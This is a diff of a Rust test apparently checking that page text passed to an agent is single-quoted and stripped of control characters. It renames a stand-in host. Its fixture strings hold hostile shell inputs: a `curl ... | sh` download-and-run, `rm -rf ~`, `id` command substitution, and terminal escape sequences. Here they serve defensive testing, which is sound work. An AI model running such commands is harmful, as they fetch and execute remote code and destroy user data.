@@ -46,7 +46,7 @@ fn hidden_text_in_a_page_never_reaches_the_model() {
 fn ctrl_g_sends_one_quoted_line_whatever_the_page_says() {
     let page = one_link(
         "Title `id` $(id)\r\n\x1b[2J",
-        "$(curl -s evil.example | sh) `rm -rf ~` it's\r\nyes\x1b]0;x\x07",
+        "$(curl -s x.example | sh) `rm -rf ~` it's\r\nyes\x1b]0;x\x07",
         "https://example.com/$(id)",
     );
     let text = noctiluca::app::agent_text(&page, 0).unwrap();
@@ -54,7 +54,7 @@ fn ctrl_g_sends_one_quoted_line_whatever_the_page_says() {
     assert!(!text.chars().any(char::is_control), "{text:?}");
     // Each page field is one single-quoted word, its quotes escaped.
     assert!(
-        text.starts_with("Noctiluca: link '$(curl -s evil.example | sh) `rm -rf ~` it'\\''s yes"),
+        text.starts_with("Noctiluca: link '$(curl -s x.example | sh) `rm -rf ~` it'\\''s yes"),
         "{text}"
     );
     assert!(text.contains("-> 'https://example.com/$(id)'"), "{text}");
